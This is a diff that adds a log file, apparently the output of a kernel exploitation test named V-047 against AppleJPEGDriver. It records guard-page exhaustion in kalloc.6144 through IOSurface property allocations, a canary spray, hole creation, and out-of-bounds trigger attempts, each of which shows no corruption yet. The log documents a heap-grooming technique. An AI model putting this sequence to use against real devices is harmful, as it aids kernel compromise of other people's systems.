@@ -1,0 +1,54 @@
+=== V-047 PGZ Exhaust + OOB Corruption ===
+PID=1143 UID=501
+
+[Phase 1] Exhausting PGZ guard pages in kalloc.6144...
+  Creating 20 IOSurfaces × 200 properties = 4000 allocs
+  Surface 0: 200 properties allocated
+  Surface 1: 200 properties allocated
+  Surface 2: 200 properties allocated
+  Surface 3: 200 properties allocated
+  Surface 4: 200 properties allocated
+  Surface 5: 200 properties allocated
+  Surface 6: 200 properties allocated
+  Surface 7: 200 properties allocated
+  Surface 8: 200 properties allocated
+  Surface 9: 200 properties allocated
+  Surface 10: 200 properties allocated
+  Surface 11: 200 properties allocated
+  Surface 12: 200 properties allocated
+  Surface 13: 200 properties allocated
+  Surface 14: 200 properties allocated
+  Surface 15: 200 properties allocated
+  Surface 16: 200 properties allocated
+  Surface 17: 200 properties allocated
+  Surface 18: 200 properties allocated
+  Surface 19: 200 properties allocated
+[+] PGZ exhaust complete: 4000 allocations in kalloc.6144
+
+[Phase 2] Spraying 100 canary properties...
+[+] Canary spray complete
+[Phase 3] Creating holes (deleting even canaries)...
+[+] Created 50 holes
+
+[Phase 4] Triggering V-047 OOB (PGZ should be exhausted)...
+[+] AppleJPEGDriver opened
+attempt=0
+  attempt 0: no corruption yet (kr=0xe00002cc)
+attempt=100
+  attempt 100: no corruption yet (kr=0xe00002cc)
+attempt=200
+  attempt 200: no corruption yet (kr=0xe00002cc)
+attempt=300
+  attempt 300: no corruption yet (kr=0xe00002cc)
+attempt=400
+  attempt 400: no corruption yet (kr=0xe00002cc)
+attempt=500
+  attempt 500: no corruption yet (kr=0xe00002cc)
+attempt=600
+  attempt 600: no corruption yet (kr=0xe00002cc)
+attempt=700
+  attempt 700: no corruption yet (kr=0xe00002cc)
+attempt=800
+  attempt 800: no corruption yet (kr=0xe00002cc)
+attempt=900
+  attempt 900: no corruption yet (kr=0xe00002cc)
